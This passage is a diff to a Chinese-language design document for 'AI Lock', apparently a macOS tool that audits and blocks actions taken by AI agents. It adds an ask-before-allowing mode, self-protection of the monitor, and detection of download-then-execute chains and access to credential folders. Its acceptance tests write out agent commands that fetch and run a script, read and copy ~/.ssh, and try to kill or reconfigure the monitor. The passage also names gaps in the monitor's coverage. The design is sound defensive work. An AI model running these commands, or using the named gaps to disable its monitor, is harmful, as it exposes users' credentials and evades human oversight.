@@ -97,6 +97,23 @@ CLI 模式仍需显式绝对目录（`/` 为全机模式），向 stdout 输出 
 
 验收补充（只用虚构文件）：在 Agent 中执行 `ssh-add -l` 应出现 `socket` 事件，开启拦截后应被拒绝而 `ssh -T git@github.com` 仍可用；`sudo -n true` 应出现 `privilege` 事件并在受限命令拦截下被拒绝；向 `~/Library/LaunchAgents` 写入 plist 应被拒绝而 `ls` 该目录成功，系统设置里新增登录项应在「最近启动项变更」出现；锁屏再解锁应在安全事件中出现会话事件；进程页应显示签名 Team ID 与 AI 归属，网络活动页状态应显示「审计扩展提供全机连接」。
 
+### 2026-12-19 询问模式、自我防护、行为链与新增事件
+
+**询问模式**（`AuditProtectionMode.ask`）：命中规则的 AUTH 请求用 `es_retain_message` 挂起，以 `auth-prompt` 事件交给主应用，主应用在屏幕右上角浮窗询问（不抢焦点、无键盘快捷键），经 IPC `answerPrompt` 回答。扩展按每条消息的 `deadline` 自行在截止前 2 秒（最长 45 秒）放行并记录 `timeout-allowed`；剩余时间不足 5 秒时不弹窗，直接放行并记录。同一 AI 根、同一规则（目录、文件、socket 模式、命令、进程或偏好设置域）的并发请求合并为一次询问；勾选「本会话记住」后，该 AI 根对该规则的后续请求按记住的答案直接回应，每分钟只记一条。保护客户端重建（策略变更、审计停止）前先放行全部挂起的请求，记住的答案随之清空。这改变了上文「处理器总是立即回应」：询问模式下回应在 `AuditPromptBroker` 的队列上完成。
+
+**自我防护**（类别 `selfProtection`，默认不勾选，随保护模式生效）：AUTH_SIGNAL / AUTH_PROC_SUSPEND_RESUME / AUTH_GET_TASK 按目标进程的可执行文件做目标静音，只收到发往 AI Lock 主程序与审计扩展自身的请求（扩展自行补上自己的路径）；`launchctl kill` 这类经 launchd 发出的信号在消息版本 9 起按 instigator 归属。应用包与 `~/Library/Application Support/AILock` 只限写入，偏好设置文件读写均受保护。例外：`agent-hook-history.sqlite3`（含 -wal / -shm）由 AI 工具中运行的 AI Lock 钩子写入，策略字段 `writeExemptions` 放行；钩子与主程序是同一个可执行文件，所以发给 AI 进程树内进程的信号、挂起和任务端口请求不拦截，受保护的只有不在任何 AI 进程树中的 AI Lock 实例（实机验收中发现：否则 AI 调用记录写入失败，Agent 也无法结束超时的钩子）。`defaults` 经 cfprefsd 写入，所以 AUTH_EXEC 额外静音 `/usr/bin/defaults`，解析参数中的 write / delete / rename / import 与目标域（含 `-app`、plist 路径形式）。用 AppleScript 让应用退出、用户在系统设置中停用扩展不在范围内。
+
+**行为链与新增事件（只记录 AI 进程树，除注明者外）**：
+
+- `exec-downloaded`：curl / wget / scp 等下载工具在 AI 树中写入的文件（含 shell 重定向：写入发生在 exec 之后），被同一 AI 根移动、复制后仍追踪，10 分钟内被同一 AI 根执行（可执行文件、shebang 脚本或交给 shell / 解释器的脚本）即记录，详情含是否加过执行权限。自己编译后运行不在此列。
+- `permission`：NOTIFY_SETMODE / SETOWNER / SETACL，只保留凭据路径、setuid / setgid 位、改属主为 root，以及给追踪中的下载文件改权限。
+- `listing`：独立 NOTIFY 客户端只订阅 READDIR，用反向目标前缀静音只接收各本地账户的 `.ssh`、`.gnupg`、`.aws`、`.azure`、`.config/gcloud`；仅在有审计根目录时存在。
+- `authorization`（全机安全事件）：NOTIFY_AUTHORIZATION_JUDGEMENT 中规则类为 user（需要用户认证）的授权，归属到 petitioner。
+- 主应用对 AI 记录的文件修改另判：Shell 启动脚本、全局 Git 配置、Git 钩子（不含 `.sample`）、启动项目录，以及写入 `/Volumes` 下的外部卷或网络共享。
+- 评估后未做：XPC_CONNECT（所有进程每秒连接大量系统服务，钥匙串读取已由 `security` 命令事件覆盖）；AUTH_MOUNT 与 `/Volumes` 写入拦截（Time Machine 等写入外部卷的流量都会经过 AUTH 处理器）。
+
+验收补充（只用虚构文件）：保护选询问，Agent 读 `~/.ssh/ailock-test-key` 应弹窗，拒绝后命令收到 Operation not permitted，允许后成功，不回答约 45 秒内放行并记录「询问超时：已放行」；`cp -r ~/.ssh /tmp/x` 只弹一次。勾选自我防护并选拦截后，Agent 执行 `pkill AILock`、`defaults write com.laogu.ailock x -bool true`、`touch /Applications/AILock.app/x` 都应被拒绝，普通终端不受影响。Agent 执行 `curl -o /tmp/t.sh https://example.com && chmod +x /tmp/t.sh && /tmp/t.sh` 应出现 `permission` 与 `exec-downloaded`；`ls ~/.ssh` 应出现 `listing`；`echo >> ~/.zshrc` 应标「Shell 启动脚本」。
+
 ## Content Filter
 
 NEFilterDataProvider 通过 `vendorConfiguration.policyData` 收取带 UUID 版本的规则；保留旧 `blockedHosts` 配置的读取兼容。至多 256 条全局精确主机/IP 和 128 条应用规则。拒绝通配符、URL、端口及畸形主机；无效配置启动失败。只读取连接元数据，不订阅或解密载荷。
